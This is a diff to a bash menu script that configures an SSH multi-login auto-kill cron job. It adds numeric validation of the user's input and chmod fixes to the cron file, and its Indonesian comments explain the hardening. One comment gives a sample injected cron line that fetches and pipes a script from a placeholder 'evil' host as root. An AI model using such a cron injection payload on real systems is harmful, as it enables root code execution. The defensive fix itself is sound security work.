@@ -28,10 +28,19 @@ echo ""
 echo -e "\033[0;34m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\033[0m"
 echo -e ""
 read -p "Select From Options [1-4 or ctrl+c to exit] :  " AutoKill
-if [ -z $AutoKill ]; then
+if [ -z "$AutoKill" ]; then
 autokill
 fi
 read -p "Multilogin Maximum Number Of Allowed: " max
+# Validasi WAJIB: $max disisipkan ke /etc/cron.d/tendang sebagai root.
+# Tanpa validasi, input berisi newline bisa menambah baris cron sembarang
+# (mis. `* * * * * root curl http://evil/x.sh | sh`) -> RCE sebagai root.
+if ! [[ "$max" =~ ^[0-9]+$ ]] || [ "$max" -lt 1 ]; then
+    echo "Masukkan angka bulat >= 1."
+    read -n 1 -s -r -p "Press any key to back on menu"
+    m-sshovpn
+    exit 1
+fi
 echo -e ""
 case $AutoKill in
                 1)
@@ -48,6 +57,9 @@ case $AutoKill in
                 echo -e "      AutoKill Every     : 5 Minutes"      
                 echo -e ""
                 echo -e "======================================"                                                                                                                                 
+                # cron mengabaikan file di /etc/cron.d yang tidak 0644
+                # (dan tidak dimiliki root). Tanpa ini autokill diam-diam mati.
+                chmod 644 /etc/cron.d/tendang 2>/dev/null
                 service cron restart >/dev/null 2>&1
                 service cron reload >/dev/null 2>&1                                                                  
                 ;;
@@ -65,6 +77,9 @@ case $AutoKill in
                 echo -e "      AutoKill Every     : 10 Minutes"
                 echo -e ""
                 echo -e "======================================"
+                # cron mengabaikan file di /etc/cron.d yang tidak 0644
+                # (dan tidak dimiliki root). Tanpa ini autokill diam-diam mati.
+                chmod 644 /etc/cron.d/tendang 2>/dev/null
                 service cron restart >/dev/null 2>&1
                 service cron reload >/dev/null 2>&1
                 ;;
@@ -82,6 +97,9 @@ case $AutoKill in
                 echo -e "      AutoKill Every     : 15 Minutes"
                 echo -e ""
                 echo -e "======================================"
+                # cron mengabaikan file di /etc/cron.d yang tidak 0644
+                # (dan tidak dimiliki root). Tanpa ini autokill diam-diam mati.
+                chmod 644 /etc/cron.d/tendang 2>/dev/null
                 service cron restart >/dev/null 2>&1
                 service cron reload >/dev/null 2>&1
                 ;;
@@ -94,6 +112,9 @@ case $AutoKill in
                 echo -e "      AutoKill MultiLogin Turned Off  "
                 echo -e ""
                 echo -e "======================================"
+                # cron mengabaikan file di /etc/cron.d yang tidak 0644
+                # (dan tidak dimiliki root). Tanpa ini autokill diam-diam mati.
+                chmod 644 /etc/cron.d/tendang 2>/dev/null
                 service cron restart >/dev/null 2>&1
                 service cron reload >/dev/null 2>&1
                 ;;
